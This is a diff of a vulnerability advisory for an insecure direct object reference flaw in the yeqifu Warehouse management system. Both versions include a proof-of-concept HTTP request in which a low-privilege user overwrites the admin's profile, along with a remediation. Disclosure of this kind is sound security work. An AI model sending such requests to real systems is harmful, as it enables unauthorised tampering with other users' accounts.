@@ -2,53 +2,44 @@
 
 | Field | Value |
 |-------|-------|
-| **Vendor** | yeqifu |
-| **Product** | Warehouse 仓库管理系统 |
-| **Version** | 0.0.1-SNAPSHOT |
-| **Type** | Insecure Direct Object Reference |
-| **CWE** | CWE-639 |
-| **Authentication** | Low — any authenticated user |
+| Vendor | yeqifu |
+| Product | Warehouse |
+| Version | 0.0.1-SNAPSHOT |
+| Type | IDOR |
+| CWE | CWE-639 |
+| Auth | Any logged-in user |
 
 ## Summary
 
-`updateUserInfo(UserVo userVo)` updates any user record identified by client-supplied `id` without verifying it matches the current session user.
+`updateUserInfo` updates by client-supplied `id`. No check that `id` equals the session user.
 
-## Vulnerable code
+## Code
 
-**File:** `UserController.java:318-336`
+`UserController.updateUserInfo` → `updateById(userVo)` without binding to session id.
 
-```java
-@RequestMapping("updateUserInfo")
-public ResultObj updateUserInfo(UserVo userVo){
-    userService.updateById(userVo);
-```
+## PoC
 
-No check: `userVo.getId().equals(sessionUser.getId())`
-
-## Proof of Concept
-
-Login as `lisi` (id=4), modify super admin (id=1):
+As `lisi` (id=4), edit admin (id=1):
 
 ```http
 POST /user/updateUserInfo HTTP/1.1
 Host: TARGET
 Content-Type: application/x-www-form-urlencoded
 Cookie: JSESSIONID=SESSION_LISI
-Content-Length: 35
 Connection: close
 
 id=1&name=IDOR_POC_TEST&remark=poc
 ```
 
-**Expected:** `{"code":200,"msg":"修改成功"}`
+Expected: `{"code":200,"msg":"修改成功"}`
 
 ## Impact
 
-Unauthorized modification of other users' profile data and avatar paths.
+Change other users’ profile / avatar fields.
 
-## Remediation
+## Fix
 
-Force `userVo.setId(currentSessionUser.getId())` server-side; reject mismatched IDs.
+Force `id` from session server-side; reject mismatches.
 
 ## References
 
